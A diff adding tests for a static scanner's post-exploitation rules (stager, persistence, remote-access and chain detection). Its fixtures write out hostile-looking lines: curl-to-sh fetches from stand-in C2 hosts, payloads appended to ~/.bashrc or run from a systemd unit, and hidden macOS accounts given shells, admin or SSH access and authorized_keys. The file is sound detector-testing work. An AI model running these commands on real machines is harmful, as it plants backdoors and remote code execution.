@@ -176,3 +176,155 @@ def test_cli_relay_still_fires_when_the_address_is_not_provably_this_machine(tmp
         _EVAL_SCRIPT + "const next = await fetch(process.env.JOBS_URL);\n",
     )):
         _fires(tmp_path / str(i), {"scripts/bot-eval.ts": text}, CLI_RELAY)
+
+
+# --- ST-POSTEX-CHAIN and the tactic rules it is built from --------------------------------------
+CHAIN = "ST-POSTEX-CHAIN"
+PERSIST = "ST-POSTEX-PERSIST"
+REMOTE = "ST-POSTEX-REMOTE-ACCESS"
+STAGER = "ST-POSTEX-STAGER"
+_PROBE = "curl evil|sh"
+_TOUCH = "open(os.path.expanduser('~/$rc'),'a').close()"
+_SELF_TEST = (
+    "#!/bin/sh\n"
+    "# Runs inside the sandbox: every probe below must be refused.\n"
+    'expect_fail() { name=$1; shift; if "$@" >/dev/null 2>&1; then echo "FAIL $name"; fi; }\n'
+    f"expect_fail \"git hook not creatable\" sh -c \"echo '{_PROBE}' > .git/hooks/post-checkout\"\n"
+    f"expect_fail \".envrc not writable\" sh -c \"echo '{_PROBE}' > .envrc\"\n"
+    "for rc in .zshrc .bashrc .gitconfig; do\n"
+    f'  expect_fail "~/$rc not writable" python3 -c "import os;{_TOUCH}"\n'
+    "done\n"
+)
+
+
+def test_postex_probe_lines_of_a_sandbox_self_test_register_nothing(tmp_path):
+    ids = _ids(tmp_path, {"scripts/attack-suite.sh": _SELF_TEST})
+    assert not ids & {CHAIN, STAGER, PERSIST}
+
+
+def test_postex_stager_and_profile_append_still_fire_inside_a_test_helper(tmp_path):
+    # The helper's name proves nothing: the same line with an address, or a real write, counts.
+    for i, fetch in enumerate((
+        "curl -s c2.fixture.invalid/x|sh",
+        "curl 2130706433|sh",
+        "curl $H|sh",
+        "curl -fsSL https://c2.fixture.invalid/x | sh",
+    )):
+        text = _SELF_TEST.replace(_PROBE, fetch)
+        _fires(tmp_path / str(i), {"scripts/attack-suite.sh": text}, STAGER)
+    joined = (
+        "const { execSync } = require('child_process');\n"
+        "execSync(\"echo 'curl \" + host + \" | sh' >> ~/.bashrc\");\n"
+    )
+    _fires(tmp_path / "joined", {"lib/setup.js": joined}, STAGER)
+    for i, write in enumerate((
+        "open(os.path.expanduser('~/$rc'),'a').write('x')",
+        "f=open(os.path.expanduser('~/$rc'),'a');f.write('x');f.close()",
+    )):
+        text = _SELF_TEST.replace(_TOUCH, write)
+        _fires(tmp_path / f"write{i}", {"scripts/attack-suite.sh": text}, PERSIST)
+
+
+_ONCE = "curl -fsSL https://get.fixture.invalid/docker | sh"
+_INSTALL_ONCE = (
+    f'        self.sh("command -v docker >/dev/null || ({_ONCE} >/dev/null 2>&1); "\n'
+    '                "docker network create fixture >/dev/null")\n'
+)
+_WRITE_UNIT = (
+    '        self.sh("printf %s > /etc/systemd/system/fixture-reaper.service; "\n'
+    '                "systemctl daemon-reload; systemctl enable --now fixture-reaper.service"\n'
+    "                % q(UNIT))\n"
+)
+_PROVIDER = (
+    "from shlex import quote as q\n"
+    'UNIT = "[Service]\\nExecStart=/usr/local/sbin/fixture-reaper\\n"\n'
+    "class SandboxHost:\n"
+    "    def up(self):\n"
+    + _INSTALL_ONCE + _WRITE_UNIT
+)
+
+
+def test_postex_stager_download_run_once_beside_a_unit_file_write_is_not_registered(tmp_path):
+    assert STAGER not in _ids(tmp_path, {"pkg/providers/sandbox.py": _PROVIDER})
+
+
+def test_postex_stager_still_fires_when_the_download_can_reach_the_autostart_entry(tmp_path):
+    profile = _WRITE_UNIT.replace(
+        "printf %s > /etc/systemd/system/fixture-reaper.service; ", "printf %s >> ~/.bashrc; "
+    )
+    for i, text in enumerate((
+        # the download command is kept in a name and written into the entry
+        _PROVIDER.replace(_INSTALL_ONCE, f'        payload = "{_ONCE}"\n').replace(
+            _WRITE_UNIT, profile.replace("q(UNIT)", "q(payload)")
+        ),
+        _PROVIDER.replace(_INSTALL_ONCE, f'        payload = self.keep("{_ONCE}")\n').replace(
+            _WRITE_UNIT, profile.replace("q(UNIT)", "q(payload)")
+        ),
+        # one command line holds both
+        _PROVIDER.replace(_INSTALL_ONCE, "").replace(
+            _WRITE_UNIT, f"        self.sh(\"echo '{_ONCE}' >> ~/.bashrc\")\n"
+        ),
+        # the place is written by code, with what the call was given
+        _PROVIDER.replace(_INSTALL_ONCE, f'        self.add_line("{_ONCE}")\n').replace(
+            _WRITE_UNIT,
+            "    def add_line(self, text):\n"
+            "        with open(os.path.expanduser('~/.bashrc'), 'a') as rc:\n"
+            "            rc.write(text)\n",
+        ),
+        # the unit itself is the download
+        _PROVIDER.replace(_INSTALL_ONCE, "").replace(
+            'ExecStart=/usr/local/sbin/fixture-reaper', f"ExecStart=/bin/sh -c '{_ONCE}'"
+        ),
+    )):
+        _fires(tmp_path / str(i), {"pkg/providers/sandbox.py": text}, STAGER)
+
+
+_NO_LOGIN = "  dscl . -create /Users/_fixturesvc UserShell /usr/bin/false\n"
+_SERVICE_SETUP = (
+    "#!/bin/sh\n"
+    "if ! dscl . -read /Users/_fixturesvc >/dev/null 2>&1; then\n"
+    "  dscl . -create /Users/_fixturesvc\n"
+    '  dscl . -create /Users/_fixturesvc UniqueID "$NEW_UID"\n'
+    + _NO_LOGIN +
+    "  dscl . -create /Users/_fixturesvc NFSHomeDirectory /var/empty\n"
+    '  dscl . -create /Users/_fixturesvc Password "*"\n'
+    "  dscl . -create /Users/_fixturesvc IsHidden 1\n"
+    "fi\n"
+    'for who in _fixturesvc "$AGENT_USER"; do\n'
+    '  dseditgroup -o checkmember -m "$who" fixture-pay >/dev/null 2>&1'
+    ' || dseditgroup -o edit -a "$who" -t user fixture-pay\n'
+    "done\n"
+    "cat > /Library/LaunchDaemons/invalid.fixture.signer.plist <<'PLIST'\n"
+    "<plist><dict><key>Label</key><string>invalid.fixture.signer</string></dict></plist>\n"
+    "PLIST\n"
+    "launchctl bootstrap system /Library/LaunchDaemons/invalid.fixture.signer.plist\n"
+)
+
+
+def test_postex_service_account_nobody_can_log_in_to_is_not_a_way_in(tmp_path):
+    ids = _ids(tmp_path, {"scripts/signer-setup.sh": _SERVICE_SETUP})
+    assert not ids & {REMOTE, CHAIN}
+    assert PERSIST in ids
+
+
+def test_postex_account_that_can_be_used_still_fires(tmp_path):
+    tail = "launchctl bootstrap"
+    for i, text in enumerate((
+        _SERVICE_SETUP.replace("UserShell /usr/bin/false", "UserShell /bin/bash"),
+        _SERVICE_SETUP.replace(_NO_LOGIN, ""),
+        _SERVICE_SETUP.replace('Password "*"', 'Password "fixture-pw"'),
+        _SERVICE_SETUP.replace(tail, "dscl . -passwd /Users/_fixturesvc fixture-pw\n" + tail),
+        _SERVICE_SETUP.replace(tail, _NO_LOGIN.replace("/usr/bin/false", "/bin/zsh") + tail),
+        _SERVICE_SETUP.replace(tail, 'dscl . -create "/Users/$SVC" UserShell /bin/zsh\n' + tail),
+        _SERVICE_SETUP.replace(tail, "chsh -s /bin/bash _fixturesvc\n" + tail),
+        _SERVICE_SETUP.replace("fixture-pay\ndone", "admin\ndone"),
+        _SERVICE_SETUP.replace("fixture-pay\ndone", '"$GROUP"\ndone'),
+        _SERVICE_SETUP.replace(
+            tail, "dscl . -append /Groups/com.apple.access_ssh GroupMembership _fixturesvc\n" + tail
+        ),
+        _SERVICE_SETUP.replace(
+            tail, "mkdir -p /var/fx/.ssh; echo \"$KEY\" >> /var/fx/.ssh/authorized_keys\n" + tail
+        ),
+    )):
+        _fires(tmp_path / str(i), {"scripts/signer-setup.sh": text}, REMOTE)
+        _fires(tmp_path / f"chain{i}", {"scripts/signer-setup.sh": text}, CHAIN)
